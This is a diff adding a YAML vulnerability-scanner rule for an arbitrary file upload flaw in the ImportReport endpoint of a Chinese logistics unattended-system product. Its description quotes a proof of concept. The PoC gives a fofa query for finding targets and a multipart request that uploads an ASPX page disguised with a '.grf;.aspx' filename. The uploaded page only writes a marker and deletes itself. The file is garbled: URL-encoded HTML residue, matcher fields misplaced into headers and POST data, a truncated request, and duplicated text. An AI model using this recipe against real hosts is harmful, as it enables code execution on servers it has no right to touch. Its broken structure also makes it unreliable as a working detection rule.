@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-5000'
+Name: '易思智能物流无人值守系统-importreport-任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/GRF/Custom/{{filename}}.aspx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/105.0.5195.102 Safari/537.36
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - 'status_code==200 && contains(body_2,"12321")'%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】易思智能物流无人值守系统-importreport-任意文件上传
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: zhinengwuliu-ImportReport-upload
+  info:
+   name: 易思智能物流无人值守系统-importreport-任意文件上传
+   author: rain
+   severity: critical
+   metadata:
+   fofa-query: body="服务热线：<span>400 9966 241</span>" || body="/api/SingleLogin/login"
+  variables:
+   filename: "{{to_lower(rand_base(10))}}"
+   boundary: "{{rand_base(16)}}"
+  requests:
+   - raw:
+   - |
+   POST /Sys_ReportFile/ImportReport?encode={{filename}} HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Macintosh;T2lkQm95X0c= Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+   Content-Type: multipart/form-data;boundary=----WebKitFormBoundary{{boundary}}
+   Content-Length: 212
+   ------WebKitFormBoundary{{boundary}}
+   Content-Disposition: form-data; name="file"; .filename="1234.grf;.aspx"
+   Content-Type: application/octet-stream
+   <%@ Page Language="C#"%><% Response.Write(111*111);System.IO.File.Delete(Server.MapPath(Request.Url.AbsolutePath)); %>
+   ------WebKitFormBoundary{{bounda
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6493）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106493
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 易思智能物流无人值守系统-importreport-任意文件上传
+    Description: |
+      【语料描述】易思智能物流无人值守系统-importreport-任意文件上传
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: zhinengwuliu-ImportReport-upload
+      info:
+       name: 易思智能物流无人值守系统-importreport-任意文件上传
+       author: rain
+       severity: critical
+       metadata:
+       fofa-query: body="服务热线：<span>400 9966 241</span>" || body="/api/SingleLogin/login"
+      variables:
+       filename: "{{to_lower(rand_base(10))}}"
+       boundary: "{{rand_base(16)}}"
+      requests:
+       - raw:
+       - |
+       POST /Sys_ReportFile/ImportReport?encode={{filename}} HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Macintosh;T2lkQm95X0c= Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+       Content-Type: multipart/form-data;boundary=----WebKitFormBoundary{{boundary}}
+       Content-Length: 212
+       ------WebKitFormBoundary{{boundary}}
+       Content-Disposition: form-data; name="file"; .filename="1234.grf;.aspx"
+       Content-Type: application/octet-stream
+       <%@ Page Language="C#"%><% Response.Write(111*111);System.IO.File.Delete(Server.MapPath(Request.Url.AbsolutePath)); %>
+       ------WebKitFormBoundary{{bounda
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6493）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6493)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6493). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
